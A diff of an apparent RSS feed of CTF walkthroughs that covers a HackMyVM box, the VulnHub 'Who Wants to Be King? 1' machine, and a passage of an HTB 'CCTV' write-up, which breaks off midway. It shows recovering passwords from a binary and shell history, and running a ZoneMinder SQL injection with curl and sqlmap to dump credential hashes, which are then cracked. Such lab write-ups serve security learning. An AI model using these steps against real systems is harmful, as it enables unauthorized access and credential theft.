+<p>I continued checking user files and inspected bash history.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat ~/.bash_history
+</span></span></code></pre></div><p>The history contained a suspicious string:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>fuck1ng0bs3rv3rs
+</span></span></code></pre></div><p><img alt="Root history" loading="lazy" src="/images/hmv/observer/root_hist.png"></p>
+<p>This appeared to be a password.</p>
+<p>Using it with the root account:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p>worked successfully.</p>
+<p><img alt="Root login" loading="lazy" src="/images/hmv/observer/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root:fuck1ng0bs3rv3rs
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMVdDepYxsi8VSucdruB3P7
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMVb6MPDxdYLLC3sxNLIOH1
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Who Wants to Be King? 1 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/who_wants_to_be_king1/</link>
       <pubDate>Mon, 20 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/who_wants_to_be_king1/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.245.58.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.245.58.27&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by recovering credentials from an exposed binary, and escalate privileges by discovering the root password through user artifacts.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/who_wants_to_be_king1/logscreen.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.245.58.27
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Output:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.245.58.27:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.245.58.27:80
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;nmap&#34;&gt;Nmap&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo nmap -sSCV 10.245.58.27 -A -p22,80 -oN nmap/ports
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Results:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.41
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;http-title: Index of /
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;http-server-header: Apache/2.4.41 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Index of /
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;31K  skeylogger
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and HTTP were exposed. The web server had directory listing enabled and exposed a single file named &lt;strong&gt;skeylogger&lt;/strong&gt;, making it the obvious target for further enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Who Wants to Be King? 1 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.245.58.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.245.58.27</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by recovering credentials from an exposed binary, and escalate privileges by discovering the root password through user artifacts.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/who_wants_to_be_king1/logscreen.png"></p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.245.58.27
+</span></span></code></pre></div><p>Output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.245.58.27:22
+</span></span><span style="display:flex;"><span>Open 10.245.58.27:80
+</span></span></code></pre></div><h4 id="nmap">Nmap</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sSCV 10.245.58.27 -A -p22,80 -oN nmap/ports
+</span></span></code></pre></div><p>Results:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.41
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>http-title: Index of /
+</span></span><span style="display:flex;"><span>http-server-header: Apache/2.4.41 (Ubuntu)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Index of /
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>31K  skeylogger
+</span></span></code></pre></div><p>Only SSH and HTTP were exposed. The web server had directory listing enabled and exposed a single file named <strong>skeylogger</strong>, making it the obvious target for further enumeration.</p>
+<p><img alt="HTTP Directory Listing" loading="lazy" src="/images/vulnhub/who_wants_to_be_king1/http.png"></p>
+<hr>
+<h3 id="analyzing-the-exposed-binary">Analyzing the Exposed Binary</h3>
+<p>The binary was downloaded for offline analysis.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget http://10.245.58.27/skeylogger
+</span></span></code></pre></div><p>Checking the file type:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>file skeylogger
+</span></span></code></pre></div><p>Output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>skeylogger: ELF 64-bit LSB pie executable, x86-64, dynamically linked,
+</span></span><span style="display:flex;"><span>with debug_info, not stripped
+</span></span></code></pre></div><p>Since the binary contained debug symbols, extracting printable strings was the next step.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>strings -n <span style="color:#ae81ff">10</span> skeylogger
+</span></span></code></pre></div><p>Among the output was a Base64-encoded string:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ZHJhY2FyeXMK
+</span></span></code></pre></div><p>Decoding it:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;ZHJhY2FyeXMK&#34;</span> | base64 -d
+</span></span></code></pre></div><p>Output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>dracarys
+</span></span></code></pre></div><p>The decoded string looked like a password. From the VM login screen, the username <strong>daenerys</strong> was already known, making SSH the next thing to try.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: daenerys
+</span></span><span style="display:flex;"><span>Password: dracarys
+</span></span></code></pre></div><p>SSH authentication succeeded.</p>
+<p><img alt="SSH Login" loading="lazy" src="/images/vulnhub/who_wants_to_be_king1/ssh_daenerys.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="inspecting-user-files">Inspecting User Files</h3>
+<p>After gaining access as <strong>daenerys</strong>, I started the usual post-exploitation enumeration.</p>
+<p>One of the first files inspected was the shell history.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat ~/.bash_history
+</span></span></code></pre></div><p>The history referenced files inside the user&rsquo;s <code>.local/share</code> directory.</p>
+<p><img alt="Bash History" loading="lazy" src="/images/vulnhub/who_wants_to_be_king1/bash_hist.png"></p>
+<p>Inside the directory was a ZIP archive.</p>
+<p>After extracting it, I found a <code>note.txt</code> file containing only part of a message.</p>
+<p><img alt="Recovered Note" loading="lazy" src="/images/vulnhub/who_wants_to_be_king1/note.png"></p>
+<p>The remaining directories did not reveal anything useful, so I searched online for the missing part of the note.</p>
+<hr>
+<h3 id="recovering-the-root-password">Recovering the Root Password</h3>
+<p>The incomplete message referenced a Game of Thrones character. Searching for the text revealed the missing name:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Khal Drogo
+</span></span></code></pre></div><p>This suggested the password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>khaldrogo
+</span></span></code></pre></div><p><img alt="Recovered Password" loading="lazy" src="/images/vulnhub/who_wants_to_be_king1/found_khal.png"></p>
+<p>Looking back at <code>.bash_history</code>, I noticed the user had switched to <strong>root</strong> immediately after reading the note. That strongly suggested the recovered password belonged to the root account.</p>
+<p>Using <code>su</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su -
+</span></span></code></pre></div><p>Password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>khaldrogo
+</span></span></code></pre></div><p>The password was correct, resulting in a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/vulnhub/who_wants_to_be_king1/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>daenerys:dracarys
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:khaldrogo
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>CCTV - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/htb/cctv/</link>
       <pubDate>Sun, 12 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/htb/cctv/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.14.24&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.129.50.93&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a SQL injection vulnerability in ZoneMinder, and escalate privileges by exploiting a vulnerable MotionEye instance.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/htb/cctv/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.129.50.93 -- -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.14 (Ubuntu Linux; protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.58
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Did not follow redirect to http://cctv.htb/
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only a few services were exposed externally, making web enumeration the next logical step.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the CCTV machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.14.24</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.129.50.93</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a SQL injection vulnerability in ZoneMinder, and escalate privileges by exploiting a vulnerable MotionEye instance.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/htb/cctv/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.129.50.93 -- -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.14 (Ubuntu Linux; protocol 2.0)
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.58
+</span></span><span style="display:flex;"><span>|_http-title: Did not follow redirect to http://cctv.htb/
+</span></span></code></pre></div><p>Only a few services were exposed externally, making web enumeration the next logical step.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http">HTTP</h3>
+<p>Browsing the target redirected all requests to <code>cctv.htb</code>, so I added the hostname to <code>/etc/hosts</code>.</p>
+<p><img alt="Hosts file" loading="lazy" src="/images/htb/cctv/hosts.png"></p>
+<p>The website appeared to belong to a security company.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/htb/cctv/http.png"></p>
+<p>While browsing, I found a <strong>Staff Login</strong> button that redirected to:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>http://cctv.htb/zm/
+</span></span></code></pre></div><p><img alt="Staff login" loading="lazy" src="/images/htb/cctv/staff_log_butt.png"></p>
+<p>The login portal was powered by <strong>ZoneMinder</strong>, an open-source video surveillance platform.</p>
+<p><img alt="ZoneMinder login" loading="lazy" src="/images/htb/cctv/zm_default.png"></p>
+<hr>
+<h3 id="zoneminder-sql-injection">ZoneMinder SQL Injection</h3>
+<p>The login page did not disclose the application version, so I first tried the default credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>admin:admin
+</span></span></code></pre></div><p>They worked, allowing access to the dashboard.</p>
+<p>Once authenticated, I confirmed the installed version.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ZoneMinder v1.37.63
+</span></span></code></pre></div><p><img alt="Version" loading="lazy" src="/images/htb/cctv/version.png"></p>
+<p>Searching for vulnerabilities affecting this version revealed a Boolean-based SQL Injection vulnerability.</p>
+<p><strong>Reference</strong></p>
+<ul>
+<li><a href="https://github.com/ZoneMinder/zoneminder/security/advisories/GHSA-qm8h-3xvf-m7j3">https://github.com/ZoneMinder/zoneminder/security/advisories/GHSA-qm8h-3xvf-m7j3</a></li>
+</ul>
+<p>The advisory included a proof of concept.</p>
+<p><img alt="PoC" loading="lazy" src="/images/htb/cctv/poc_zm.png"></p>
+<p>Testing the vulnerable endpoint confirmed the issue.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl --cookie <span style="color:#e6db74">&#34;ZMSESSID=&lt;session&gt;&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">&#34;http://cctv.htb/zm/index.php?view=request&amp;request=event&amp;action=removetag&amp;tid=1&#34;</span>
+</span></span></code></pre></div><p><img alt="curl PoC" loading="lazy" src="/images/htb/cctv/curl.png"></p>
+<hr>
+<h3 id="dumping-credentials">Dumping Credentials</h3>
+<p>The advisory also provided a ready-to-use <code>sqlmap</code> command.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sqlmap -u <span style="color:#e6db74">&#34;http://cctv.htb/zm/index.php?view=request&amp;request=event&amp;action=removetag&amp;tid=1&#34;</span>
+</span></span></code></pre></div><p>Enumeration was extremely slow, so I manually enumerated the database before dumping the user credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sqlmap -u <span style="color:#e6db74">&#34;http://cctv.htb/zm/index.php?view=request&amp;request=event&amp;action=removetag&amp;tid=1&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--batch <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--risk<span style="color:#f92672">=</span><span style="color:#ae81ff">3</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--level<span style="color:#f92672">=</span><span style="color:#ae81ff">5</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--cookie<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;ZMSESSID=&lt;session&gt;&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--dbms<span style="color:#f92672">=</span>MySQL <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-D zm <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-T Users <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-C Id,Username,Password <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--dump
+</span></span></code></pre></div><p>The password hashes were successfully extracted.</p>
+<p><img alt="Hashes" loading="lazy" src="/images/htb/cctv/hases.png"></p>
+<p>I cracked them with John the Ripper.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john --wordlist<span style="color:#f92672">=</span>~/wordlists/rockyou.txt creds/hashes
+</span></span></code></pre></div><p>One of the hashes produced valid SSH credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mark:opensesame
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>SSH was the only exposed remote login service, so I authenticated with the recovered credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: mark
+</span></span><span style="display:flex;"><span>Password: opensesame
+</span></span></code></pre></div><p>The login was successful.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/htb/cctv/ssh_mark.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="mark--sa_mark">mark → sa_mark</h3>
+<p>The first thing I checked was the user&rsquo;s sudo privileges.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>No sudo permissions were available.</p>
+<p>I also checked Mark&rsquo;s home directory but found nothing useful. While enumerating other users, I noticed the <code>sa_mark</code> home directory, although I didn&rsquo;t have permission to access it.</p>
+<p><img alt="Permission denied" loading="lazy" src="/images/htb/cctv/no_perm_sa_mark.png"></p>
+<hr>
+<h3 id="internal-services">Internal Services</h3>
+<p>Continuing manual enumeration, I found two interesting directories.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/opt/containerd
+</span></span><span style="display:flex;"><span>/opt/video
+</span></span></code></pre></div><p>I couldn&rsquo;t access <code>containerd</code>, but <code>/opt/video/backups</code> contained a <code>server.log</code> file that didn&rsquo;t reveal anything useful.</p>
+<p><img alt="Opt directory" loading="lazy" src="/images/htb/cctv/opt.png"></p>
+<p>Next, I checked for listening services.</p>
+<p>Besides SSH and MySQL, two internal ports stood out.</p>
+<p><img alt="Open ports" loading="lazy" src="/images/htb/cctv/intr_ports.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>8765
+</span></span><span style="display:flex;"><span>8554
+</span></span></code></pre></div><p>Port <code>8765</code> responded to HTTP requests, so I forwarded it over SSH.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -f -N -L 8765:127.0.0.1:8765 mark@cctv.htb
+</span></span></code></pre></div><p>Browsing to <code>http://127.0.0.1:8765</code> revealed a <strong>MotionEye</strong> instance.</p>
+<p><img alt="MotionEye" loading="lazy" src="/images/htb/cctv/motion_eye..png"></p>
+<hr>
+<h3 id="motioneye-enumeration">MotionEye Enumeration</h3>
+<p>Mark&rsquo;s credentials did not work on MotionEye.</p>
+<p>After some research, I found that MotionEye stores its configuration in:</p>
